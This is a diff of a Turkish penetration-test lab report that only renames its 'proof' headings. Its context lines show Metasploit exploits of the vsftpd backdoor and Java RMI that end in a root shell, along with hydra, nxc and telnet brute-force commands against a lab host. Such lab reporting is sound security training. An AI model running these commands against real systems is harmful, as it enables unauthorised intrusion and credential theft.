@@ -57,7 +57,7 @@ msf6 exploit(unix/ftp/vsftpd_234_backdoor) > set RHOSTS 192.168.184.129
 msf6 exploit(unix/ftp/vsftpd_234_backdoor) > run
 ```
 
-**Kanıt (Proof of Concept):**
+**Kanıt:**
 Exploit başarıyla çalıştırılmış ve `whoami` komutunun çıktısı, hedef sistemde **`root`** yetkilerinde oturum elde edildiğini doğrulamıştır.
 <img src="resimler/image-5.png" width="100%">
 
@@ -76,7 +76,7 @@ msf6 auxiliary(scanner/telnet/telnet_login) > set PASS_FILE /home/kali/Desktop/p
 msf6 auxiliary(scanner/telnet/telnet_login) > run
 ```
 
-**Kanıt (Proof of Concept):**
+**Kanıt:**
 Saldırı sonucunda `user:user` ve `msfadmin:msfadmin` olmak üzere iki adet geçerli kimlik bilgisi tespit edilmiştir.
 <img src="resimler/image-6.png" width="100%">
 
@@ -91,7 +91,7 @@ SSH servisine yönelik, modern ve etkili bir araç olan `nxc` (NetExec) kullanı
 nxc ssh 192.168.184.129 -u user.txt -p pass.txt --continue-on-success
 ```
 
-**Kanıt (Proof of Concept):**
+**Kanıt:**
 Saldırı sonucunda `nxc` çıktısı, başarılı girişleri `(Pwned!)` olarak işaretleyerek birden fazla zayıf hesabı doğrulamıştır.
 <img src="resimler/image-8.png" width="100%">
 
@@ -106,7 +106,7 @@ Kritik bir dosya paylaşım servisi olan Samba'ya yönelik, `hydra` aracı kulla
 hydra -L /home/kali/Desktop/user.txt -P /home/kali/Desktop/pass.txt 192.168.184.129 smb
 ```
 
-**Kanıt (Proof of Concept):**
+**Kanıt:**
 `hydra` aracı, belirtilen listelerdeki denemeler sonucunda geçerli kimlik bilgilerini başarıyla tespit etmiştir.
 <img src="resimler/image-7.png" width="100%">
 
@@ -124,7 +124,7 @@ msf6 exploit(multi/misc/java_rmi_server) > run
 meterpreter > shell
 ```
 
-**Kanıt (Proof of Concept):**
+**Kanıt:**
 Exploit sonucunda elde edilen Meterpreter oturumu üzerinden `shell` komutuna geçilmiş ve `whoami` komutu, sisteme **`root`** yetkilerinde tam erişim sağlandığını doğrulamıştır.        
 <img src="resimler/image-11.png" width="100%">
 
